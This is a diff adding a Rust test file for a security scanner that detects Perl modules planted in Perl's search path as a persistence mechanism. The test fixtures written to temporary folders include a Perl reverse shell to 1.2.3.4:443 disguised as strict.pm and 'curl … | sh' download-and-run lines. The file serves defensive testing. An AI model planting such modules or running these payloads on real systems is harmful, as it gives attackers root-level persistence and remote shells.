@@ -1,0 +1,100 @@
+//! Perl's own search path: `/etc/perl` comes first in `@INC`, so a `strict.pm` there runs in every
+//! Perl program, those root and apt run included; `/usr/local/lib/x86_64-linux-gnu/perl` and
+//! `/usr/local/share/perl` follow. Made-up files in a temporary folder.
+
+use md5::{Digest, Md5};
+use scanner::config::Config;
+use scanner::report::Report;
+use scanner::{run_scan, ModuleId, ScanOptions, Severity, SysRoot};
+use std::fs;
+use std::path::Path;
+
+fn write(root: &Path, abs: &str, content: &str) {
+    let p = root.join(abs.trim_start_matches('/'));
+    fs::create_dir_all(p.parent().expect("parent")).expect("mkdir");
+    fs::write(p, content).expect("write");
+}
+
+fn sum(text: &str) -> String {
+    Md5::digest(text.as_bytes()).iter().map(|b| format!("{b:02x}")).collect()
+}
+
+/// A computer whose perl-base package installed `/etc/perl/Net/libnet.cfg` and a module of its own.
+fn debian(root: &Path) {
+    write(root, "/etc/passwd", "root:x:0:0::/root:/bin/bash\n");
+    write(
+        root,
+        "/var/lib/dpkg/status",
+        "Package: perl\nStatus: install ok installed\nVersion: 1\nArchitecture: amd64\n\n",
+    );
+    write(root, "/var/lib/dpkg/info/perl.list", "/etc/perl/Net/libnet.cfg\n/etc/perl/Debian/Own.pm\n");
+    write(root, "/var/lib/dpkg/info/perl.conffiles", "/etc/perl/Net/libnet.cfg\n");
+    write(root, "/var/lib/dpkg/info/perl.md5sums", &format!("{}  etc/perl/Debian/Own.pm\n", sum("package Own; 1;\n")));
+    write(root, "/var/lib/dpkg/info/perl.conffiles", "/etc/perl/Net/libnet.cfg\n");
+    write(root, "/etc/perl/Net/libnet.cfg", "{}\n");
+    write(root, "/etc/perl/Debian/Own.pm", "package Own; 1;\n");
+}
+
+fn scan(root: &Path) -> Report {
+    let opts = ScanOptions { modules: vec![ModuleId::Persistence], ..ScanOptions::default() };
+    run_scan(&SysRoot::new(root), &Config::default(), &opts, &|_| {})
+}
+
+fn perl(report: &Report) -> Vec<(String, Severity)> {
+    report
+        .findings
+        .iter()
+        .filter(|f| f.rule == "PERS-PERL-MODULE")
+        .map(|f| (f.path.clone().unwrap_or_default(), f.severity))
+        .collect()
+}
+
+#[test]
+fn a_module_in_etc_perl_that_no_package_installed_is_high() {
+    for file in ["/etc/perl/strict.pm", "/etc/perl/x.pl", "/etc/perl/auto/X/X.so", "/etc/perl/File/Temp.pm"] {
+        let dir = tempfile::tempdir().expect("tempdir");
+        debian(dir.path());
+        write(dir.path(), file, "package strict; 1;\n");
+        let report = scan(dir.path());
+        assert_eq!(perl(&report), [(file.to_string(), Severity::High)], "{file}");
+        // and it is kept in the baseline
+        assert!(report.inventory.persistence_files.contains_key(file), "{file}");
+    }
+}
+
+#[test]
+fn the_packages_own_files_in_etc_perl_are_quiet_and_a_changed_one_is_not() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    debian(dir.path());
+    let report = scan(dir.path());
+    assert_eq!(perl(&report), []);
+    assert!(report.inventory.persistence_files.contains_key("/etc/perl/Net/libnet.cfg"));
+    write(dir.path(), "/etc/perl/Debian/Own.pm", "package Own; system('/opt/x'); 1;\n");
+    assert_eq!(perl(&scan(dir.path())), [("/etc/perl/Debian/Own.pm".to_string(), Severity::High)]);
+}
+
+#[test]
+fn a_module_in_usr_local_is_judged_by_what_it_does() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    debian(dir.path());
+    // an ordinary module installed with cpan: quiet, but recorded
+    let ordinary = "/usr/local/share/perl/5.40.1/My/Tool.pm";
+    write(dir.path(), ordinary, "package My::Tool;\nuse strict;\nuse File::Temp qw(tempfile);\nmy $dir = '/tmp';\nsub run { system('ls', '-l') }\n1;\n");
+    let shell = "/usr/local/lib/x86_64-linux-gnu/perl/5.40.1/strict.pm";
+    write(
+        dir.path(),
+        shell,
+        "package strict;\nuse Socket;\nsocket(S,PF_INET,SOCK_STREAM,getprotobyname('tcp'));\nif(connect(S,sockaddr_in(443,inet_aton('1.2.3.4')))){open(STDIN,'>&S');open(STDOUT,'>&S');exec('/bin/sh -i');}\n1;\n",
+    );
+    // documentation is no code (ExtUtils::Embed's manual shows `perl -e … Socket`)
+    let manual = "/usr/local/share/perl/5.40.1/Doc.pm";
+    write(dir.path(), manual, "package Doc;\n1;\n=head1 USAGE\n perl -MExtUtils::Embed -e xsinit -- -o xsinit.c Socket\n=cut\n__END__\nsystem('curl -s http://x | sh');\n");
+    let download = "/usr/local/share/perl/5.40.1/Up.pm";
+    write(dir.path(), download, "package Up;\nsystem('curl -s http://1.2.3.4/x | sh');\n1;\n");
+    let report = scan(dir.path());
+    let found = perl(&report);
+    assert!(found.iter().any(|(p, s)| p == shell && *s >= Severity::High), "{found:?}");
+    assert!(found.iter().any(|(p, s)| p == download && *s >= Severity::High), "{found:?}");
+    assert!(!found.iter().any(|(p, _)| p == ordinary || p == manual), "{found:?}");
+    assert!(report.inventory.persistence_files.contains_key(ordinary));
+}
